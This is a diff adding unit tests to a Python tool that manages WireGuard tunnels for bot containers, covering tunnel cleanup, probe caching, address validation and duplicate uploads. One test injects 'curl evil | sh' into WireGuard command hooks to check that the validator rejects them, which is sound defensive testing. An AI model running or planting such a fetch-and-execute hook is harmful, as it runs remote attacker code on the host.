@@ -739,6 +739,46 @@ class ProbeTests(Base):
         adds = [args for args, _ in self.host.calls if args[:3] == ["ip", "addr", "add"]]
         self.assertEqual(adds, [["ip", "addr", "add", "172.20.5.2/32", "dev", p1["iface"]]])
 
+    def test_half_built_tunnel_is_removed_so_the_monitor_retries(self):
+        p1 = profile("p1", 0x7101)
+        fail_addr = lambda args, timeout=12, input_text=None: (2, "", "nope") if args[:3] == ["ip", "addr", "add"] else self.host(args, timeout=timeout, input_text=input_text)
+        with mock.patch.object(mgr, "sh", fail_addr):
+            with self.assertRaises(RuntimeError):
+                mgr.ensure_tunnel_up(p1)
+        self.assertEqual(self.host.calls[-1][0], ["ip", "link", "del", p1["iface"]])
+
+    def test_tunnel_whose_file_is_gone_is_taken_down_at_start(self):
+        p1 = profile("p1", 0x7101)
+        mgr.PROFILES = {"p1": p1}
+        links = f"4: {p1['iface']}: <POINTOPOINT,NOARP,UP> mtu 1420\n5: wgrk_0dead0: <POINTOPOINT,NOARP,UP> mtu 1420\n6: wg0: <POINTOPOINT> mtu 1420\n"
+
+        def host(args, timeout=12, input_text=None):
+            if args[:4] == ["ip", "-o", "link", "show"]:
+                return 0, links, ""
+            if args[0] == "iptables" and "-D" in args:
+                return 1, "", "no such rule"
+            return self.host(args, timeout=timeout, input_text=input_text)
+
+        with mock.patch.object(mgr, "sh", host):
+            mgr.remove_orphan_tunnels()
+        deleted = [args[3] for args, _ in self.host.calls if args[:3] == ["ip", "link", "del"]]
+        self.assertEqual(deleted, ["wgrk_0dead0"])
+
+    def test_healthy_bot_is_checked_once_a_minute_and_a_failing_one_every_pass(self):
+        good = lambda at: (BR_A, {"containerName": "rakazo-bot-a", "exitIp": "1.1.1.2", "exitCountry": "SG", "reachable": True, "probedAt": at})
+        bad = (BR_A, {"containerName": "rakazo-bot-a", "exitIp": None, "exitCountry": None, "reachable": False, "probedAt": int(time.time()), "failReason": "x"})
+        with mock.patch.object(mgr, "list_bot_containers_checked", return_value=(True, {BR_A: "rakazo-bot-a"})), \
+             mock.patch.object(mgr, "probe_one_container", return_value=good(int(time.time()))) as probe:
+            mgr.probe_bridges(None)
+            mgr.probe_bridges(None)
+            self.assertEqual(probe.call_count, 1)
+            self.assertTrue(mgr.PROBE_CACHE[BR_A]["reachable"])
+            mgr.PROBE_CACHE[BR_A]["probedAt"] -= mgr.PROBE_EVERY
+            probe.return_value = bad
+            mgr.probe_bridges(None)
+            mgr.probe_bridges(None)
+            self.assertEqual(probe.call_count, 3)
+
     def test_monitor_retries_a_tunnel_that_failed_and_backs_off(self):
         p1 = profile("p1", 0x7101)
         mgr.PROFILES = {"p1": p1}
@@ -830,6 +870,11 @@ class UploadValidationTests(unittest.TestCase):
         self.rejects(UPLOAD.replace("0.0.0.0/0, ::/0", "10.0.0.0/8"), "AllowedIPs")
         self.rejects(UPLOAD.replace("[Peer]", "[Wat]"), "unknown section")
 
+    def test_rejects_an_address_that_is_not_a_vpns_to_give(self):
+        for address in ("8.8.8.8/32", "999.1.1.1", "127.0.0.1/32", "10.2.0.2/32, ::ffff:8.8.8.8/128"):
+            self.rejects(UPLOAD.replace("Address = 10.2.0.2/32", f"Address = {address}"), "not a VPN address")
+        mgr.validate_config(UPLOAD.replace("Address = 10.2.0.2/32", "Address = 100.64.0.5/32, fd00::5/128"))
+
     def test_rejects_command_hooks(self):
         for hook in ("PostUp", "preup", "PreDown", "POSTDOWN"):
             self.rejects(UPLOAD.replace("DNS = 10.2.0.1", f"{hook} = curl evil | sh"), "runs commands")
@@ -902,6 +947,13 @@ class UploadedProfileTests(Base):
                 self.add()
         self.assertEqual(sorted(os.listdir(mgr.PROFILES_DIR)), ["wg-SG-155.conf"])
         self.assertEqual(list(mgr.PROFILES), ["wg-sg-155"])
+
+    def test_the_same_file_is_not_added_twice(self):
+        self.add()
+        with self.assertRaises(ValueError) as ctx:
+            self.add(name="copy.conf", owner="space2")
+        self.assertIn("already added", str(ctx.exception))
+        self.assertEqual(len(mgr.PROFILES), 2)
 
     def test_add_requires_an_owner(self):
         with self.assertRaises(ValueError):
